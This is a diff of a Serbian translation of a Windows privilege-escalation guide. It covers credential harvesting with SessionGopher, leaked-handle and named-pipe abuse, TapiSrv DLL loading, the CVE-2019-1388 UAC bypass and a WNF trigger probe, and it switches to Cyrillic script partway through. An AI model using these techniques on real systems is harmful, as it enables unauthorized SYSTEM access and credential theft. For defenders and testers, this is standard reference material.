-Alat [**SessionGopher**](https://github.com/Arvanaghi/SessionGopher) traži **sesije**, **korisnička imena** i **lozinke** koje čuva nekoliko alata koji te podatke čuvaju u nešifrovanom tekstu (PuTTY, WinSCP, FileZilla, SuperPuTTY i RDP).
+Alatka [**SessionGopher**](https://github.com/Arvanaghi/SessionGopher) pretražuje **sesije**, **korisnička imena** i **lozinke** za različite alatke koje čuvaju ove podatke u čistom tekstu (PuTTY, WinSCP, FileZilla, SuperPuTTY i RDP).
 
 ```bash
 Import-Module path\to\SessionGopher.ps1;
@@ -2142,30 +2142,30 @@ Invoke-SessionGopher -AllDomain -o
 Invoke-SessionGopher -AllDomain -u domain.com\adm-arvanaghi -p s3cr3tP@ss
 ```
 
-## <span class="translation-source-anchor" id="leaked-handlers"></span>Procureli handle-ovi
+## <span class="translation-source-anchor" id="leaked-handlers"></span>Procureli rukovaoci
 
-Zamislite da **proces koji radi kao SYSTEM otvori novi proces** (`OpenProcess()`) sa **punim pristupom**. Isti proces **takođe kreira novi proces** (`CreateProcess()`) **sa niskim privilegijama, ali koji nasleđuje sve otvorene handle-ove glavnog procesa**.\
-Zatim, ako imate **pun pristup procesu sa niskim privilegijama**, možete preuzeti **otvoreni handle za kreirani privilegovani proces** pomoću `OpenProcess()` i **ubaciti shellcode**.\
-[Pročitajte ovaj primer za više informacija o tome **kako otkriti i iskoristiti ovu ranjivost**.](leaked-handle-exploitation.md)\
-[Pročitajte ovaj **drugi članak za potpunije objašnjenje kako testirati i zloupotrebiti više otvorenih handle-ova procesa i niti nasleđenih uz različite nivoe dozvola (ne samo pun pristup)**](http://dronesec.pw/blog/2019/08/22/exploiting-leaked-process-and-thread-handles/).
+Zamislite da **proces koji se izvršava kao SYSTEM otvara novi proces** (`OpenProcess()`) sa **potpunim pristupom**. Isti proces **takođe kreira novi proces** (`CreateProcess()`) **sa niskim privilegijama, ali nasleđuje sve otvorene ručke glavnog procesa**.\
+Zatim, ako imate **potpun pristup procesu sa niskim privilegijama**, možete da preuzmete **otvorenu ručku do kreiranog procesa sa visokim privilegijama** pomoću `OpenProcess()` i **ubacite šel-kod**.\
+[Pročitajte ovaj primer za više informacija o tome **kako da otkrijete i iskoristite ovu ranjivost**.](leaked-handle-exploitation.md)\
+[Pročitajte ovaj **drugi tekst za potpunije objašnjenje kako da testirate i zloupotrebite dodatne otvorene ručke procesa i niti nasleđene sa različitim nivoima dozvola (ne samo potpunim pristupom)**](http://dronesec.pw/blog/2019/08/22/exploiting-leaked-process-and-thread-handles/).
 
-## <span class="translation-source-anchor" id="named-pipe-client-impersonation"></span>Lažno predstavljanje kao klijent imenovane cevi
+## <span class="translation-source-anchor" id="named-pipe-client-impersonation"></span>Imitiranje klijenta imenovanog kanala
 
-Segmenti deljene memorije, poznati kao **cevi**, omogućavaju komunikaciju između procesa i prenos podataka.
+Segmenti deljene memorije, poznati kao **kanali**, omogućavaju komunikaciju između procesa i prenos podataka.
 
-Windows pruža funkciju pod nazivom **imenovane cevi**, koja omogućava nepovezanim procesima da dele podatke, čak i preko različitih mreža. To liči na arhitekturu klijent/server, sa ulogama definisanim kao **server imenovane cevi** i **klijent imenovane cevi**.
+Windows nudi funkciju pod nazivom **imenovani kanali**, koja omogućava nepovezanim procesima da dele podatke, čak i preko različitih mreža. To podseća na arhitekturu klijent/server, sa ulogama definisanim kao **server imenovanog kanala** i **klijent imenovanog kanala**.
 
-Kada **klijent** šalje podatke kroz cev, **server** koji je postavio cev može da **preuzme identitet** **klijenta**, pod uslovom da ima potrebna **SeImpersonate** prava. Ako otkrijete **privilegovani proces** koji komunicira putem cevi koju možete da oponašate, možete da **steknete više privilegije** preuzimanjem identiteta tog procesa čim stupi u interakciju sa cevi koju ste postavili. Uputstva za izvođenje takvog napada možete pronaći [**ovde**](named-pipe-client-impersonation.md) i [**ovde**](#from-high-integrity-to-system).
+Kada **klijent** pošalje podatke kroz kanal, **server** koji je uspostavio kanal može da **preuzme identitet** **klijenta**, pod uslovom da ima potrebna prava **SeImpersonate** . Identifikovanje **procesa sa visokim privilegijama** koji komunicira preko kanala koji možete da oponašate pruža priliku da **dobijete više privilegije** preuzimanjem identiteta tog procesa kada stupi u interakciju sa kanalom koji ste uspostavili. Uputstva za izvođenje takvog napada možete pronaći [**ovde**](named-pipe-client-impersonation.md) i [**ovde**](#from-high-integrity-to-system).
 
-Takođe, sledeći alat omogućava **presretanje komunikacije putem imenovane cevi pomoću alata kao što je burp:** [**https://github.com/gabriel-sztejnworcel/pipe-intercept**](https://github.com/gabriel-sztejnworcel/pipe-intercept) **a ovaj alat omogućava da izlistate i pregledate sve cevi kako biste pronašli načine za eskalaciju privilegija** [**https://github.com/cyberark/PipeViewer**](https://github.com/cyberark/PipeViewer)
+Takođe, sledeći alat omogućava da **presretnete komunikaciju imenovanog kanala pomoću alata kao što je Burp:** [**https://github.com/gabriel-sztejnworcel/pipe-intercept**](https://github.com/gabriel-sztejnworcel/pipe-intercept) **i ovaj alat omogućava da izlistate i pregledate sve kanale kako biste pronašli načine za eskalaciju privilegija** [**https://github.com/cyberark/PipeViewer**](https://github.com/cyberark/PipeViewer)
 
-## <span class="translation-source-anchor" id="telephony-tapsrv-remote-dword-write-to-rce"></span>Telephony tapsrv: udaljeni DWORD upis koji vodi do RCE-a
+## <span class="translation-source-anchor" id="telephony-tapsrv-remote-dword-write-to-rce"></span>Udaljeni upis DWORD vrednosti preko Telephony tapsrv-a do izvršavanja koda
 
-Servis Telephony (TapiSrv) u serverskom režimu izlaže `\\pipe\\tapsrv` (MS-TRP). Udaljeni autentifikovani klijent može da zloupotrebi putanju asinhronih događaja zasnovanu na mailslot mehanizmu kako bi `ClientAttach` pretvorio u proizvoljan **upis od 4 bajta** u bilo koju postojeću datoteku u koju `NETWORK SERVICE` može da piše, a zatim stekao administratorska prava za Telephony i učitao proizvoljnu DLL biblioteku u kontekstu servisa. Ceo postupak:
+Telephony servis (TapiSrv) u režimu servera izlaže `\\pipe\\tapsrv` (MS-TRP). Udaljeni autentifikovani klijent može da zloupotrebi asinhroni put događaja zasnovan na mailslot-u i pretvori `ClientAttach` u proizvoljan **upis od 4 bajta** u bilo koju postojeću datoteku u koju `NETWORK SERVICE` može da piše, a zatim dobije administratorska prava za Telephony i učita proizvoljnu DLL biblioteku kao servis. Ceo postupak:
 
-- `ClientAttach` sa `pszDomainUser` postavljenim na postojeću putanju na koju je moguće pisati → servis je otvara pomoću `CreateFileW(..., OPEN_EXISTING)` i koristi je za upise asinhronih događaja.
-- Svaki događaj upisuje `InitContext`, koji napadač kontroliše, iz `Initialize` u taj handle. Registrujte aplikaciju za liniju pomoću `LRegisterRequestRecipient` (`Req_Func 61`), pokrenite `TRequestMakeCall` (`Req_Func 121`), preuzmite događaj pomoću `GetAsyncEvents` (`Req_Func 0`), a zatim poništite registraciju ili zaustavite aplikaciju da biste ponovili determinističke upise.
-- Dodajte sebe u `[TapiAdministrators]` u `C:\Windows\TAPI\tsec.ini`, ponovo se povežite, a zatim pozovite `GetUIDllName` sa proizvoljnom putanjom do DLL biblioteke da biste izvršili `TSPI_providerUIIdentify` kao `NETWORK SERVICE`.
+- `ClientAttach` sa parametrom `pszDomainUser` podešenim na postojeću putanju u koju može da se piše → servis je otvara pomoću `CreateFileW(..., OPEN_EXISTING)` i koristi je za asinhrone upise događaja.
+- Svaki događaj upisuje vrednost `InitContext`, kojom napadač može da upravlja, iz funkcije `Initialize` u tu ručku. Registrujte linijsku aplikaciju pomoću `LRegisterRequestRecipient` (`Req_Func 61`), pokrenite `TRequestMakeCall` (`Req_Func 121`), preuzmite događaje pomoću `GetAsyncEvents` (`Req_Func 0`), a zatim je odjavite/isključite da biste ponovili determinističke upise.
+- Dodajte sebe u `[TapiAdministrators]` u datoteci `C:\Windows\TAPI\tsec.ini`, ponovo se povežite, a zatim pozovite `GetUIDllName` sa proizvoljnom putanjom DLL biblioteke da biste izvršili `TSPI_providerUIIdentify` kao `NETWORK SERVICE`.
 
 Više detalja:
 
@@ -2173,23 +2173,23 @@ Više detalja:
 telephony-tapsrv-arbitrary-dword-write-to-rce.md
 {{#endref}}
 
-## <span class="translation-source-anchor" id="misc"></span>Razno
+## <span class="translation-source-anchor" id="misc"></span>Ostalo
 
-### <span class="translation-source-anchor" id="ekstenzije-datoteka-koje-mogu-da-izvršavaju-sadržaj-u-windows-u"></span><span class="translation-source-anchor" id="file-extensions-that-could-execute-stuff-in-windows"></span>Ekstenzije datoteka koje mogu da pokrenu sadržaj u Windows-u
+### <span class="translation-source-anchor" id="file-extensions-that-could-execute-stuff-in-windows"></span>Ekstenzije datoteka koje mogu da pokrenu sadržaj u Windowsu
 
 Pogledajte stranicu **[https://filesec.io/](https://filesec.io/)**
 
-### <span class="translation-source-anchor" id="zloupotreba-protocol-handler-a--shellexecute-preko-markdown-renderera"></span><span class="translation-source-anchor" id="protocol-handler--shellexecute-abuse-via-markdown-renderers"></span>Zloupotreba rukovalaca protokola / ShellExecute putem Markdown renderera
+### <span class="translation-source-anchor" id="protocol-handler--shellexecute-abuse-via-markdown-renderers"></span>Zloupotreba rukovalaca protokolima / ShellExecute preko Markdown prikazivača
 
-Markdown linkovi na koje može da se klikne, a koji se prosleđuju funkciji `ShellExecuteExW`, mogu da aktiviraju opasne URI rukovaoce (`file:`, `ms-appinstaller:` ili bilo koju registrovanu šemu) i izvrše datoteke koje napadač kontroliše u kontekstu trenutnog korisnika. Pogledajte:
+Klikabilni Markdown linkovi prosleđeni funkciji `ShellExecuteExW` mogu pokrenuti opasne URI rukovaoce (`file:`, `ms-appinstaller:` ili bilo koju registrovanu šemu) i izvršiti datoteke pod kontrolom napadača kao trenutni korisnik. Pogledajte:
 
 {{#ref}}
 ../protocol-handler-shell-execute-abuse.md
 {{#endref}}
 
-### <span class="translation-source-anchor" id="praćenje-komandnih-linija-u-potrazi-za-lozinkama"></span><span class="translation-source-anchor" id="monitoring-command-lines-for-passwords"></span>**Praćenje komandnih linija radi pronalaženja lozinki**
+### <span class="translation-source-anchor" id="monitoring-command-lines-for-passwords"></span>**Praćenje komandnih linija radi otkrivanja lozinki**
 
-Kada dobijete shell sa pravima korisnika, možda postoje zakazani zadaci ili drugi procesi koji se izvršavaju i **prosleđuju akreditive u komandnoj liniji**. Skripta ispod beleži komandne linije procesa svake dve sekunde i poredi trenutno stanje sa prethodnim, prikazujući sve razlike.
+Kada dobijete shell kao korisnik, mogu postojati zakazani zadaci ili drugi procesi koji se izvršavaju i **prosleđuju akreditive u komandnoj liniji**. Skripta u nastavku beleži komandne linije procesa svake dve sekunde i upoređuje trenutno stanje sa prethodnim, prikazujući sve razlike.
 
 ```bash
 while($true)
@@ -2203,13 +2203,13 @@ while($true)
 
 ## <span class="translation-source-anchor" id="stealing-passwords-from-processes"></span>Krađa lozinki iz procesa
 
-## <span class="translation-source-anchor" id="od-korisnika-sa-niskim-privilegijama-do-ntauthority-system-cve-2019-1388--uac-bypass"></span><span class="translation-source-anchor" id="from-low-priv-user-to-ntauthority-system-cve-2019-1388--uac-bypass"></span>Od korisnika sa niskim privilegijama do NT\AUTHORITY SYSTEM (CVE-2019-1388) / Zaobilaženje UAC-a
+## <span class="translation-source-anchor" id="from-low-priv-user-to-ntauthority-system-cve-2019-1388--uac-bypass"></span>Od korisnika sa niskim privilegijama do NT\AUTHORITY SYSTEM (CVE-2019-1388) / zaobilaženje UAC-a
 
-Ako imate pristup grafičkom interfejsu (preko konzole ili RDP-a) i UAC je omogućen, u nekim verzijama Microsoft Windows-a moguće je pokrenuti terminal ili bilo koji drugi proces kao "NT\AUTHORITY SYSTEM" iz naloga korisnika bez privilegija.
+Ako imate pristup grafičkom interfejsu (preko konzole ili RDP-a) i UAC je omogućen, u nekim verzijama Microsoft Windows-a moguće je pokrenuti terminal ili neki drugi proces kao „NT\AUTHORITY SYSTEM“ iz korisničkog naloga bez privilegija.
 
-Ova ranjivost omogućava istovremeno povećanje privilegija i zaobilaženje UAC-a. Pored toga, nije potrebno ništa instalirati, a binarni fajl koji se koristi tokom postupka potpisao je i izdao Microsoft.
+Ovo omogućava istovremenu eskalaciju privilegija i zaobilaženje UAC-a pomoću iste ranjivosti. Pored toga, nije potrebno ništa instalirati, a binarnu datoteku koja se koristi tokom procesa potpisao je i izdao Microsoft.
 
-Neki od pogođenih sistema su sledeći:
+Neki od pogođenih sistema su:
 
 ```
 SERVER
@@ -2233,7 +2233,7 @@ Windows 10 1703	15063	link NOT opened
 Windows 10 1709	16299	link NOT opened
 ```
 
-Da bi se iskoristila ova ranjivost, neophodno je izvršiti sledeće korake:
+Da biste iskoristili ovu ranjivost, potrebno je da izvršite sledeće korake:
 
 ```
 1) Right click on the HHUPD.EXE file and run it as Administrator.
@@ -2257,7 +2257,7 @@ Sve potrebne datoteke i informacije nalaze se u sledećem GitHub repozitorijumu:
 
 https://github.com/jas502n/CVE-2019-1388<sup>[[35]](#references)</sup>
 
-## <span class="translation-source-anchor" id="od-administrator-medium-do-high-integrity-level--uac-bypass"></span><span class="translation-source-anchor" id="from-administrator-medium-to-high-integrity-level--uac-bypass"></span>Od srednjeg do visokog nivoa integriteta administratora / zaobilaženje UAC-a
+## <span class="translation-source-anchor" id="from-administrator-medium-to-high-integrity-level--uac-bypass"></span>Od srednjeg nivoa integriteta administratora do visokog nivoa integriteta / zaobilaženje UAC-a
 
 Pročitajte ovo da biste **saznali više o nivoima integriteta**:
 
@@ -2266,31 +2266,31 @@ Pročitajte ovo da biste **saznali više o nivoima integriteta**:
 integrity-levels.md
 {{#endref}}
 
-Zatim **pročitajte ovo da biste saznali više o UAC-u i zaobilaženju UAC-a:**
+Zatim **pročitajte ovo da biste saznali više o UAC-u i načinima zaobilaženja UAC-a:**
 
 
 {{#ref}}
 ../authentication-credentials-uac-and-efs/uac-user-account-control.md
 {{#endref}}
 
-## <span class="translation-source-anchor" id="junction-i-direktorijuma-za-otpremanje-unutar-direktorijuma-koji-se-poslužuje"></span><span class="translation-source-anchor" id="upload-directory-junctions-into-a-served-root"></span>Preusmeravanje direktorijuma za otpremanje pomoću NTFS spojeva u korenski direktorijum koji opslužuje veb-server
+## <span class="translation-source-anchor" id="upload-directory-junctions-into-a-served-root"></span>Otpremanje NTFS spojeva direktorijuma u korenski direktorijum koji se poslužuje
 
-Aplikacija može da napravi poddirektorijum za otpremanje čije je ime predvidljivo, upiše u njega datoteku pod imenom koje zadaje pozivalac, a zatim obradi tu datoteku. Ako korisnik s malim privilegijama može da ukloni taj poddirektorijum i zameni ga NTFS spojem pre nego što server upiše datoteku, upis može da prati spoj do direktorijuma koji opslužuje veb-server. Skripta smeštena tamo može da se izvrši pod identitetom veb-servisa ako server izvršava datoteke tog tipa. Ovo je mogućnost proizvoljnog upisa specifična za aplikaciju; direktorijum za otpremanje u koji je moguć upis ili postojeći spoj sami po sebi to ne dokazuju.
+Aplikacija može da napravi predvidljiv poddirektorijum za otpremanje, upiše u njega naziv datoteke koji je prosledio pozivalac, a zatim obradi datoteku. Ako korisnik sa niskim privilegijama može da ukloni i zameni taj poddirektorijum NTFS spojem pre upisivanja na strani servera, upis može preko spoja dospeti u direktorijum koji se poslužuje na vebu. Skripta postavljena tamo može da se pokrene pod identitetom veb-usluge ako server izvršava tu vrstu datoteke. Ovo je granica proizvoljnog upisa specifična za aplikaciju; direktorijum za otpremanje sa dozvolom za upis ili postojeći spoj sami po sebi to ne dokazuju.
 
-Proverite tačan način formiranja putanje i trenutak upisa u rukovaocu otpremanjem, efektivne dozvole korisnika za brisanje i kreiranje u tom poddirektorijumu, efektivne ACL-ove odredišta, da li proces koji upisuje datoteku prati tačke preusmeravanja i da li veb-server izvršava datoteke na tom odredištu. Odvojeno potvrdite identitet procesa koji upisuje datoteku i identitet procesa veb-servera. Pasivno prikupljanje podataka može da pokaže ACL-ove direktorijuma i metapodatke o tačkama preusmeravanja, ali ne može da utvrdi ponašanje rukovaoca niti da li će do buduće zamene direktorijuma spojem doći. Ako se izvršavanje odvija pod servisnim nalogom, proverite **stvarni token procesa** pre nego što razmotrite bilo koji zaseban način iskorišćavanja privilegija tokena.
+Proverite tačno formiranje putanje i vremenski raspored u rukovaocu otpremanja, efektivne dozvole korisnika za brisanje i kreiranje poddirektorijuma, efektivne ACL-ove odredišta, da li program za upis prati tačke za ponovno tumačenje i da li veb-server izvršava datoteke na tom odredištu. Zasebno potvrdite identitete procesa programa za upis i veb-servera. Pasivni popis može da prikaže ACL-ove direktorijuma i metapodatke o ponovnom tumačenju, ali ne može da utvrdi ponašanje rukovaoca niti buduću zamenu spojem. Ako se izvršavanje odvija pod servisnim nalogom, proverite **stvarni token procesa** pre razmatranja zasebnog puta za iskorišćavanje privilegija tokena.
 
-## <span class="translation-source-anchor" id="čišćenje-privilegovanog-zakazanog-zadatka-pokrenuto-preko-wnf-a"></span><span class="translation-source-anchor" id="wnf-triggered-privileged-scheduled-task-cleanup"></span>Čišćenje koje obavlja privilegovani zakazani zadatak pokrenut WNF-om
+## <span class="translation-source-anchor" id="wnf-triggered-privileged-scheduled-task-cleanup"></span>Čišćenje privilegovanog zakazanog zadatka pokrenuto preko WNF-a
 
-Zakazani zadatak koji ne dozvoljava ručno pokretanje ipak može da ima okidač dostupan korisnicima bez privilegija. Kada proveravate privilegovani zadatak, izvezite njegov XML i pregledajte **sve** okidače, kao i DACL zadatka, njegov identitet za izvršavanje i radnju. Konkretno, `WnfStateChangeTrigger` označava stanje Windows Notification Facility (WNF); ako to stanje, na koje se primenjuju bezbednosne dozvole, dozvoljava trenutnom korisniku da objavi ažuriranje, korisnik može posredno da pokrene zadatak pod identitetom koji mu je dodeljen uprkos `<AllowStartOnDemand>false</AllowStartOnDemand>`.<sup>[[43]](#references)</sup>
+Zakazani zadatak koji onemogućava ručno pokretanje ipak može da izloži okidač dostupan korisniku bez privilegija. При провери привилегованог задатка извезите његов XML и прегледајте **све** окидаче, као и DACL задатка, налог и радњу. Нарочито, `WnfStateChangeTrigger` наводи стање Windows Notification Facility (WNF); ако то стање, заштићено дозволама, омогућава тренутном кориснику да објави ажурирање, корисник може посредно да покрене задатак под конфигурисаним идентитетом упркос `<AllowStartOnDemand>false</AllowStartOnDemand>`.<sup>[[43]](#references)</sup>
 
-Na primer, Recall zadatak `\Microsoft\Windows\WindowsAI\Recall\PolicyConfiguration` izvršavao se kao SYSTEM, prihvatao je ažuriranja WNF stanja `7508BCA32C079E41` od standardnog korisnika, a zatim proveravao `%LOCALAPPDATA%\CoreAIPlatform.00\UKP\{GUID}` čak i kada je Recall bio onemogućen.<sup>[[43]](#references)</sup>
+На пример, задатак Recall `\Microsoft\Windows\WindowsAI\Recall\PolicyConfiguration` радио је као SYSTEM, прихватао ажурирања WNF стања `7508BCA32C079E41` од стандардног корисника, а затим проверавао `%LOCALAPPDATA%\CoreAIPlatform.00\UKP\{GUID}` чак и када је Recall био онемогућен.<sup>[[43]](#references)</sup>
 
 ```powershell
 schtasks /query /tn "<TASK>" /xml > task.xml
 Select-String -Path .\task.xml -Pattern 'WnfStateChangeTrigger|StateName|UserId|ClassId|AllowStartOnDemand'
 ```
 
-Da biste proverili dostupnost, razrešite `ZwUpdateWnfStateData` iz `ntdll.dll`, pošaljite prazno ažuriranje za naziv stanja od osam bajtova i uporedite povratni status sa podacima o poslednjem izvršavanju zadatka ili aktivnošću u Procmon-u. Sledeća skraćena proba koristi niz bajtova iz primera zadatka Recall; zamenite ga bajtovima izvezenim za zadatak koji se testira.<sup>[[43]](#references)</sup>
+Да бисте проверили могућност покретања, разрешите `ZwUpdateWnfStateData` из `ntdll.dll`, пошаљите празно ажурирање за осмобајтни назив стања и упоредите повратни статус са подацима о последњем покретању задатка или активношћу у Procmon-у. Следећи скраћени тест користи низ бајтова из примера задатка Recall; замените га бајтовима извезеним за задатак који тестирате.<sup>[[43]](#references)</sup>
 
 ```c
 #include <windows.h>
@@ -2305,33 +2305,33 @@ int main(void) {
 }
 ```
 
-### <span class="translation-source-anchor" id="pretvaranje-rekurzivnog-čišćenja-u-privilegovano-brisanje"></span><span class="translation-source-anchor" id="turning-recursive-cleanup-into-privileged-deletion"></span>Pretvaranje rekurzivnog čišćenja u brisanje sa privilegijama
+### <span class="translation-source-anchor" id="turning-recursive-cleanup-into-privileged-deletion"></span>Претварање рекурзивног чишћења у привилеговано брисање
 
-Koristan mehanizam nije samo okidač, već rutina za čišćenje sa privilegijama koja prihvata direktorijum pod kontrolom napadača. Pratite operaciju od nabrajanja do konačne izmene: otkrivanje profila i sesija, izbor potomaka pomoću džoker-znaka, `SHCreateItemFromParsingName` i `IFileOperation::DeleteItem` snažni su pokazatelji da će se kroz prethodno proverenu putanju kasnije prolaziti rekurzivno. Ako se potomci ne otvaraju u odnosu na pouzdane deskriptore direktorijuma i ne proveravaju pre brisanja, napadač može da promeni razrešavanje putanje između nabrajanja i upotrebe.<sup>[[43]](#references)</sup>
+Корисни механизам није само окидач, већ привилегована рутина за чишћење која прихвата директоријум под контролом нападача. Пратите операцију од набрајања до коначне измене: откривање профила/сесија, подређене ставке изабране џокерима, `SHCreateItemFromParsingName` и `IFileOperation::DeleteItem` снажни су показатељи да ће се раније проверена путања касније рекурзивно обилазити. Ако се потомци не отварају у односу на поуздане ручке директоријума и не проверавају пре брисања, нападач може да промени разрешавање путање између набрајања и употребе.<sup>[[43]](#references)</sup>
 
-Uparite WNF okidač sa [zamenom pomoću oplock mehanizma, junction veze i simboličke veze Object Manager-a](#from-folder-contents-delete-to-system-eop) opisanom u nastavku: oplock zaustavlja rutinu za čišćenje nakon što izabere legitimnog potomka, dok se nadređeni direktorijum u koji se može pisati zamenjuje tako da nastavljeno brisanje sa privilegijama preko `\RPC Control` razrešava putanju do zaštićenog cilja. U lancu napada na Recall to je dovelo do brisanja `C:\Config.Msi` sa privilegijama naloga SYSTEM, što je bilo neophodno za dokumentovanu tehniku vraćanja MSI instalacije na prethodno stanje.<sup>[[31]](#references)[[43]](#references)</sup>
+Упарите WNF окидач са [oplock-ом, junction-ом и заменом симболичке везе Object Manager-а](#from-folder-contents-delete-to-system-eop) описаним у наставку: oplock паузира програм за чишћење након што изабере легитимну подређену ставку, док се уписиви предак замењује, тако да привилеговано брисање, након наставка, разрешава путању преко `\RPC Control` до заштићене мете. У ланцу напада Recall то је омогућило брисање `C:\Config.Msi` са привилегијама SYSTEM, потребно за документовану технику враћања MSI промена.<sup>[[31]](#references)[[43]](#references)</sup>
 
-### <span class="translation-source-anchor" id="ugnježdeni-potomci-zaobilaze-površne-ispravke-reparse-tačaka"></span><span class="translation-source-anchor" id="nested-descendants-bypass-shallow-reparse-point-fixes"></span>Ugnježđeni potomci zaobilaze površne ispravke za reparse point
+### <span class="translation-source-anchor" id="nested-descendants-bypass-shallow-reparse-point-fixes"></span>Угнежђени потомци заобилазе површне исправке за тачке поновног рашчлањивања
 
-Provera samo korena pod kontrolom napadača i njegovog neposrednog potomka ne obezbeđuje rekurzivno brisanje zasnovano na putanjama. Ostavite te proverene objekte legitimnim, a zamenu pomoću junction veze i oplock mehanizma premestite u još jednog potomka ispod njih; `IFileOperation::DeleteItem` na kraju stiže do neproverenog potomka i prati njegov novi cilj. CVE-2026-20941 nastao je upravo zbog ove vrste nepotpune ispravke: prvi patch za Recall proveravao je `UKP` i direktorijum čije ime ima oblik GUID-a, ali je zadržao staru operaciju rekurzivnog brisanja.<sup>[[43]](#references)</sup>
+Провера само корена директоријума под контролом нападача и његове непосредне подређене ставке не обезбеђује рекурзивно брисање засновано на путањи. Оставите те проверене објекте легитимним, а замену junction-а/oplock-а преместите у додатну подређену ставку испод њих; `IFileOperation::DeleteItem` ће на крају стићи до непровереног потомка и пратити његову нову мету. CVE-2026-20941 настао је управо због овакве непотпуне исправке: прва закрпа за Recall проверила је `UKP` и директоријум чији је назив био у облику GUID-а, али је задржала стару операцију рекурзивног брисања.<sup>[[43]](#references)</sup>
 
-Bezbedan obrazac je da se **svaki potomak** otvori u odnosu na već pouzdan deskriptor direktorijuma, da se pribavi i proveri konačno razrešena putanja ili objekat, pa da se nalog za brisanje primeni na taj provereni deskriptor. Nemojte proveriti prefiks pa se zatim vratiti na rekurzivno brisanje zasnovano na putanjama. Pri pregledu patch-a proverite i strukture na stvarnom mestu poziva: u ovom slučaju, pregled `OBJECT_ATTRIBUTES` tokom izvršavanja na `NtCreateFile` pokazao je da `RootDirectory` nije null i da je ime `{GUID}\\secure_file.lock` relativno, čime je opovrgnut obmanjujući izlaz dekompajlera koji je ukazivao na drugi mehanizam `FILE_DELETE_ON_CLOSE`.<sup>[[43]](#references)</sup>
+Безбедан образац подразумева отварање **сваког потомка** у односу на већ поуздану ручку директоријума, добијање и проверу коначно разрешене путање/објекта и примену ознаке за брисање на ту проверену ручку. Немојте проверавати префикс, а затим се враћати рекурзивном брисању заснованом на путањи. Током прегледа закрпе проверите и структуре на стварном месту позива: у овом случају, преглед структуре `OBJECT_ATTRIBUTES` током извршавања у `NtCreateFile` показао је да `RootDirectory` није null и да је назив `{GUID}\\secure_file.lock` релативан, чиме је оповргнут погрешан излаз декомпајлера који је наговештавао постојање другог механизма `FILE_DELETE_ON_CLOSE`.<sup>[[43]](#references)</sup>
 
-## <span class="translation-source-anchor" id="od-proizvoljnog-brisanjapomeranjapreimenovanja-direktorijuma-do-system-eop"></span><span class="translation-source-anchor" id="from-arbitrary-folder-deletemoverename-to-system-eop"></span>Od proizvoljnog brisanja, premeštanja ili preimenovanja fascikle do eskalacije privilegija na SYSTEM
+## <span class="translation-source-anchor" id="from-arbitrary-folder-deletemoverename-to-system-eop"></span>Од произвољног брисања/премештања/преименовања директоријума до EoP-а са привилегијама SYSTEM
 
-Tehnika je opisana [**u ovom članku na blogu**](https://www.zerodayinitiative.com/blog/2022/3/16/abusing-arbitrary-file-deletes-to-escalate-privilege-and-other-great-tricks), a kod za eksploataciju je [**dostupan ovde**](https://github.com/thezdi/PoC/tree/main/FilesystemEoPs).<sup>[[31]](#references)[[32]](#references)</sup>
+Техника описана [**у овом блог посту**](https://www.zerodayinitiative.com/blog/2022/3/16/abusing-arbitrary-file-deletes-to-escalate-privilege-and-other-great-tricks), са примером експлоатационог кода [**доступним овде**](https://github.com/thezdi/PoC/tree/main/FilesystemEoPs).<sup>[[31]](#references)[[32]](#references)</sup>
 
-Napad se u osnovi sastoji od zloupotrebe funkcije za vraćanje na prethodno stanje u Windows Installer-u, kako bi se tokom deinstalacije legitimne datoteke zamenile zlonamernim. Za to napadač mora da napravi **zlonamerni MSI instalacioni paket** koji će se koristiti za preuzimanje kontrole nad fasciklom `C:\Config.Msi`. Windows Installer će kasnije tu fasciklu koristiti za čuvanje datoteka za vraćanje na prethodno stanje tokom deinstalacije drugih MSI paketa, pri čemu će te datoteke biti izmenjene tako da sadrže zlonamerni sadržaj.
+Napad se u osnovi sastoji od zloupotrebe funkcije vraćanja promena programa Windows Installer kako bi se legitimne datoteke zamenile zlonamernim tokom procesa deinstalacije. Za to napadač mora da napravi **zlonamerni MSI instalacioni program** koji će se koristiti za preuzimanje kontrole nad fasciklom `C:\Config.Msi`, koju će Windows Installer kasnije koristiti za smeštanje datoteka za vraćanje promena tokom deinstalacije drugih MSI paketa, pri čemu bi te datoteke bile izmenjene tako da sadrže zlonamerni sadržaj.
 
-### <span class="translation-source-anchor" id="ubacivanje-putanje-za-čišćenje-u-windows-installer-com-cve-2025-27727"></span><span class="translation-source-anchor" id="windows-installer-com-cleanup-path-injection-cve-2025-27727"></span>Umetanje putanje za čišćenje preko COM interfejsa Windows Installer-a (CVE-2025-27727)
+### <span class="translation-source-anchor" id="windows-installer-com-cleanup-path-injection-cve-2025-27727"></span>Ubacivanje putanje za čišćenje kroz Windows Installer COM (CVE-2025-27727)
 
-Klijent sa niskim privilegijama može da pristupi servisu `msiexec.exe` koji radi kao SYSTEM preko COM objekta `CMsiConfigurationManager` (CLSID/IID `{000C101C-0000-0000-C000-000000000046}`). Obrnutim inženjeringom identifikovani su relevantni pozivi `IMsiServer`: `MsiBeginTransactionW` na pomeraju `0xA0` u vtable tabeli, `SetEEUIDirectoryAndFilter` na `0xC8` i `CleanupTempPackages` na `0x50`. Ovi nazivi i pomeraji utvrđeni su obrnutim inženjeringom i mogu se razlikovati između verzija.<sup>[[41]](#references)</sup>
+Klijent sa niskim nivoom privilegija može da pristupi usluzi `msiexec.exe` koja radi kao SYSTEM preko COM objekta `CMsiConfigurationManager` (CLSID/IID `{000C101C-0000-0000-C000-000000000046}`). Obrnuti inženjering je utvrdio da su relevantni pozivi `IMsiServer` interfejsa `MsiBeginTransactionW` na pomeraju vtable-a `0xA0`, `SetEEUIDirectoryAndFilter` na `0xC8` i `CleanupTempPackages` na `0x50`. Ovi nazivi i pomeraji utvrđeni su obrnutim inženjeringom i mogu se razlikovati između verzija.<sup>[[41]](#references)</sup>
 
-Za korisnika koji nije administrator, `SetEEUIDirectoryAndFilter` preuzima identitet pozivaoca samo dok otvara zadatu putanju pomoću `DELETE`, `FILE_FLAG_BACKUP_SEMANTICS` i `FILE_FLAG_OPEN_REPARSE_POINT`. Time se potvrđuje da pozivalac može da obriše direktorijum i izbegava se praćenje reparse point-a, ali se provereni objekat datoteke **ne** vezuje za kasnije čišćenje niti se potvrđuje da ga je kreirao Windows Installer.<sup>[[41]](#references)</sup>
